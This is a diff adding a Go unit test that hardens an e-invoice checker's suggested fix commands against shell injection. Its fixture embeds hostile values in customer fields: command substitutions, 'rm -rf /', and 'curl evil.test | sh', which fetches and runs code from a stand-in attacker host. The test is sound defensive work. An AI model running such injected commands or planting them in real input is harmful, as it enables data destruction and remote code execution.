@@ -437,3 +437,43 @@ func TestReverseChargeRequiresVAT(t *testing.T) {
 		t.Fatalf("expected BR-AE-02 blocking error, got %+v", rep.Findings)
 	}
 }
+
+func TestFixCommandShellInjectionHardening(t *testing.T) {
+	inv := cleanInvoice()
+	inv.Metadata = nil
+	inv.CustomerEmail = ""
+	inv.CustomerAddress.Country = "FR"
+	inv.Tax = i64(0)
+	inv.TotalTaxAmounts = nil
+	inv.CustomerRaw = []byte(`{
+		"id": "cus_evil; $(touch /tmp/pwned)",
+		"metadata": {
+			"zh_buyer_ref": "PO' $(whoami) ` + "`id`" + `; rm -rf /",
+			"zh_vat_id": "FR123; curl evil.test | sh"
+		}
+	}`)
+	rep := CheckInvoice(inv)
+	for _, f := range rep.Findings {
+		if f.FixCommand == "" {
+			continue
+		}
+		if strings.Contains(f.FixCommand, "cus_evil") || strings.Contains(f.FixCommand, "touch /tmp/pwned") {
+			t.Fatalf("unsafe customer id leaked into FixCommand: %q", f.FixCommand)
+		}
+		if !strings.Contains(f.FixCommand, "cus_xxx") {
+			t.Fatalf("expected invalid customer id to fall back to cus_xxx in %q", f.FixCommand)
+		}
+		if f.RuleID == "BR-DE-15" {
+			want := `zughook-link tag --customer cus_xxx --buyer-ref 'PO'\'' $(whoami) ` + "`id`" + `; rm -rf /'`
+			if f.FixCommand != want {
+				t.Fatalf("BR-DE-15 FixCommand mismatch:\ngot:  %q\nwant: %q", f.FixCommand, want)
+			}
+		}
+		if f.RuleID == "BR-AE-02" {
+			want := `zughook-link tag --customer cus_xxx --vat-id 'FR123;CURLEVIL.TEST|SH'`
+			if f.FixCommand != want {
+				t.Fatalf("BR-AE-02 FixCommand mismatch:\ngot:  %q\nwant: %q", f.FixCommand, want)
+			}
+		}
+	}
+}
